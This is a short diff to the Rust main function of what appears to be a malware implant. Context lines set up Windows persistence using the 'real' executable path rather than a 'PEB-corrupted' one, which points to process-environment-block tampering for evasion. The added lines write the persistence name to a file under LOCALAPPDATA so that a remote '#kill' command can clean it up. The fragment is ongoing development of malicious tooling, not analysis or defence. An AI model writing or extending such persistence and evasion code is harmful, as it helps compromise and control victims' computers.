@@ -69,6 +69,9 @@ fn main() {
 
     // pass REAL path to persistence — not the PEB-corrupted one
     features::persist::setup_persistence(&persist_name, &real_exe_path);
+    // store name for cleanup on #kill
+    let name_file = format!("{}\\pers_name", std::env::var("LOCALAPPDATA").unwrap_or_default());
+    let _ = std::fs::write(&name_file, &persist_name);
 
     unsafe {
         use windows::Win32::System::Console::GetConsoleWindow;
